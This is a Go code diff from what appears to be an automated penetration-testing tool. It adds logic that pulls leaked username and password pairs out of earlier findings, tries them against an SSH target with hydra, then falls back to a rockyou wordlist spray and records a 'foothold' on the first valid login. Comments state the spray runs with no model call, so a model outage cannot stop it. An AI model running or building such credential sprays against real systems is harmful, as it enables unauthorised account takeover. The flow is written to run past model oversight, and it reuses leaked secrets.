@@ -58,23 +58,75 @@ func credentialFlowSSHPort(facts []*db.Node, assets []*db.Asset) int {
 	return 0
 }
 
-// writeCredentialUserList writes the built-in username list into tempDir and
-// returns its path. hydra needs a file, not an inline list.
-func writeCredentialUserList(tempDir string) (string, error) {
+// writeCredentialUserList writes the username list into tempDir and returns its
+// path: any usernames a config leak supplied first, then the built-in list,
+// deduplicated. hydra needs a file, not an inline list.
+func writeCredentialUserList(tempDir string, leaked [][2]string) (string, error) {
+	seen := map[string]bool{}
+	var users []string
+	add := func(u string) {
+		u = strings.TrimSpace(u)
+		if u == "" || seen[u] {
+			return
+		}
+		seen[u] = true
+		users = append(users, u)
+	}
+	for _, p := range leaked {
+		add(p[0])
+	}
+	for _, u := range credentialFlowUsers {
+		add(u)
+	}
 	path := filepath.Join(tempDir, "users.txt")
-	body := strings.Join(credentialFlowUsers, "\n") + "\n"
-	if err := os.WriteFile(path, []byte(body), 0o600); err != nil {
+	if err := os.WriteFile(path, []byte(strings.Join(users, "\n")+"\n"), 0o600); err != nil {
 		return "", err
 	}
 	return path, nil
 }
 
-// runCredentialFlow sprays hydra with the rockyou wordlist against an SSH target
-// the enumerate phase recorded, records a foothold fact on the first valid
-// login, and always records a foothold_flow activity row. It makes no model
-// call: a model outage cannot stop or choose this spray. A missing wordlist is
-// recorded as evidence and no process is started.
-func (s *Server) runCredentialFlow(ctx context.Context, t *Task, goal string, facts []*db.Node, assets []*db.Asset) ([]string, bool) {
+// gatherLeakedCredentials parses credential pairs out of the task's fact and
+// finding payloads, so a config-flow leak (SNMP walk, exposed config) feeds the
+// credential spray.
+func gatherLeakedCredentials(facts []*db.Node, findings []*db.Node) [][2]string {
+	var b strings.Builder
+	for _, set := range [][]*db.Node{facts, findings} {
+		for _, n := range set {
+			if n != nil && len(n.Payload) > 0 {
+				b.Write(n.Payload)
+				b.WriteByte('\n')
+			}
+		}
+	}
+	return parseLeakedCredentials(b.String())
+}
+
+// writeCombos writes non-empty user:secret pairs to path, one per line, for a
+// hydra -C spray. It returns false when no pair has both fields.
+func writeCombos(path string, pairs [][2]string) (bool, error) {
+	var b strings.Builder
+	for _, p := range pairs {
+		if p[0] == "" || p[1] == "" {
+			continue
+		}
+		b.WriteString(p[0])
+		b.WriteByte(':')
+		b.WriteString(p[1])
+		b.WriteByte('\n')
+	}
+	if b.Len() == 0 {
+		return false, nil
+	}
+	return true, os.WriteFile(path, []byte(b.String()), 0o600)
+}
+
+// runCredentialFlow sprays hydra against an SSH target the enumerate phase
+// recorded: first any exact user:pass pairs a config leak supplied, then the
+// rockyou wordlist. It records a foothold fact on the first valid login and
+// always records a foothold_flow activity row. It makes no model call: a model
+// outage cannot stop or choose this spray. A missing wordlist is recorded as
+// evidence and no process is started.
+func (s *Server) runCredentialFlow(ctx context.Context, t *Task, goal string, facts []*db.Node, assets []*db.Asset, leaked [][2]string) ([]string, bool) {
 	host := typedEnumHost(goal)
 	port := credentialFlowSSHPort(facts, assets)
 	if host == "" || port == 0 {
@@ -88,21 +140,43 @@ func (s *Server) runCredentialFlow(ctx context.Context, t *Task, goal string, fa
 	}
 	defer os.RemoveAll(tempDir)
 
+	var evidence []string
+
+	// Leaked credentials first: try the exact pairs before the broad spray.
+	if len(leaked) > 0 {
+		comboFile := filepath.Join(tempDir, "combos.txt")
+		if ok, werr := writeCombos(comboFile, leaked); werr == nil && ok {
+			if cargs, cerr := buildHydraComboArgs(host, port, comboFile); cerr == nil {
+				cctx, cancel := context.WithTimeout(ctx, credentialSprayTimeout)
+				out, _ := runExternal(cctx, "hydra", cargs)
+				cancel()
+				if creds := parseHydraCredentials(out); len(creds) > 0 {
+					if rerr := recordFootholdFact(t.Store, footholdKindCredential, "ssh", creds[0].User); rerr != nil {
+						log.Printf("[foothold] record credential fact: %v", rerr)
+					}
+					s.recordFootholdFlow(t, flowCredential, "foothold")
+					return append(evidence, EvidenceExploitationSucceeded, "credential flow foothold proto=ssh source=config-leak"), true
+				}
+				evidence = append(evidence, "credential flow leaked-pairs no-foothold")
+			}
+		}
+	}
+
 	pass, err := rockyouPath(tempDir)
 	if err != nil {
 		// Error text contains wordlist-missing; do not exec hydra.
 		s.recordFootholdFlow(t, flowCredential, "executed")
-		return []string{"credential flow " + err.Error()}, false
+		return append(evidence, "credential flow "+err.Error()), false
 	}
-	users, err := writeCredentialUserList(tempDir)
+	users, err := writeCredentialUserList(tempDir, leaked)
 	if err != nil {
 		s.recordFootholdFlow(t, flowCredential, "executed")
-		return []string{"credential flow userlist error"}, false
+		return append(evidence, "credential flow userlist error"), false
 	}
 	args, err := buildHydraArgs(sshBruteSpec{Host: host, Port: port, UserList: users, PassList: pass, Threads: sshBruteMaxThreads})
 	if err != nil {
 		s.recordFootholdFlow(t, flowCredential, "executed")
-		return []string{"credential flow " + err.Error()}, false
+		return append(evidence, "credential flow "+err.Error()), false
 	}
 
 	cctx, cancel := context.WithTimeout(ctx, credentialSprayTimeout)
@@ -113,8 +187,8 @@ func (s *Server) runCredentialFlow(ctx context.Context, t *Task, goal string, fa
 			log.Printf("[foothold] record credential fact: %v", rerr)
 		}
 		s.recordFootholdFlow(t, flowCredential, "foothold")
-		return []string{EvidenceExploitationSucceeded, "credential flow foothold proto=ssh"}, true
+		return append(evidence, EvidenceExploitationSucceeded, "credential flow foothold proto=ssh"), true
 	}
 	s.recordFootholdFlow(t, flowCredential, "executed")
-	return []string{"credential flow executed proto=ssh foothold=absent"}, false
+	return append(evidence, "credential flow executed proto=ssh foothold=absent"), false
 }
